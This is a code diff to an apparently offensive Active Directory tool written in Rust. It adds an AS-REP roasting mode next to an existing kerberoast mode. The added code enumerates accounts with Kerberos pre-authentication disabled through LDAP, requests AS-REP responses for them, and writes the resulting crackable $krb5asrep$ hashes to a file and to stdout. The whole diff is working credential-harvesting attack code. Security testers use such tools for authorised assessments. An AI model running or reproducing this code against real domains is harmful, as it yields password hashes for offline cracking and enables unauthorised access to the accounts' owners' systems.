@@ -33,6 +33,10 @@ fn main() -> anyhow::Result<()> {
     if cli.kerberoast {
         return run_kerberoast(&cli);
     }
+    // AS-REP roasting: enumerate pre-auth-disabled accounts and roast them (no creds needed to roast).
+    if cli.asrep_roast {
+        return run_asrep_roast(&cli);
+    }
 
     let started = now();
 
@@ -431,6 +435,78 @@ fn run_kerberoast(cli: &Cli) -> anyhow::Result<()> {
     std::fs::write(&path, body).with_context(|| format!("writing {}", path.display()))?;
     info!(
         "kerberoast: wrote {} hash(es) to {}",
+        hashes.len(),
+        path.display()
+    );
+    for h in &hashes {
+        println!("{h}");
+    }
+    Ok(())
+}
+
+/// AS-REP roast mode: LDAP-enumerate `DONT_REQ_PREAUTH` accounts, send a bare AS-REQ to each, and
+/// write the crackable `$krb5asrep$` hashes to `<output>/asrep_roast.txt` (also echoed to stdout).
+/// The roast needs no credentials; the LDAP bind (for enumeration) uses `--username`/`--password`.
+fn run_asrep_roast(cli: &Cli) -> anyhow::Result<()> {
+    let dc = cli
+        .dc
+        .as_deref()
+        .or(cli.target.as_deref())
+        .filter(|d| !d.is_empty())
+        .ok_or_else(|| {
+            anyhow::anyhow!("--asrep-roast requires --dc (the domain controller / KDC)")
+        })?;
+    let realm = cli
+        .domain
+        .as_deref()
+        .filter(|d| !d.is_empty())
+        .ok_or_else(|| anyhow::anyhow!("--asrep-roast requires --domain (the Kerberos realm)"))?;
+    let password = load_password(cli)?;
+
+    let accounts = discovery::ldap::discover_no_preauth_accounts(
+        dc,
+        cli.domain.as_deref(),
+        cli.base_dn.as_deref(),
+        cli.username.as_deref(),
+        password.as_deref(),
+        discovery::ldap::LdapTls {
+            ldaps: cli.ldaps,
+            insecure: cli.ldap_insecure,
+        },
+    )
+    .context("LDAP pre-auth-disabled enumeration")?;
+    info!(
+        "asrep-roast: {} account(s) with pre-auth disabled",
+        accounts.len()
+    );
+
+    let mut hashes = Vec::new();
+    for sam in &accounts {
+        match sm_krb::as_rep_roast(dc, realm, sam) {
+            Ok((etype, cipher)) => {
+                match sm_krb::krb5asrep_hash(etype, sam, &realm.to_uppercase(), &cipher) {
+                    Ok(h) => {
+                        info!("asrep-roasted {sam} (etype {etype})");
+                        hashes.push(h);
+                    }
+                    Err(e) => warn!("{sam}: hash extract: {e}"),
+                }
+            }
+            Err(e) => warn!("{sam}: AS-REP roast: {e}"),
+        }
+    }
+
+    std::fs::create_dir_all(&cli.output)
+        .with_context(|| format!("creating {}", cli.output.display()))?;
+    let path = cli.output.join("asrep_roast.txt");
+    let body = if hashes.is_empty() {
+        String::new()
+    } else {
+        format!("{}\n", hashes.join("\n"))
+    };
+    std::fs::write(&path, body).with_context(|| format!("writing {}", path.display()))?;
+    info!(
+        "asrep-roast: wrote {} hash(es) to {}",
         hashes.len(),
         path.display()
     );
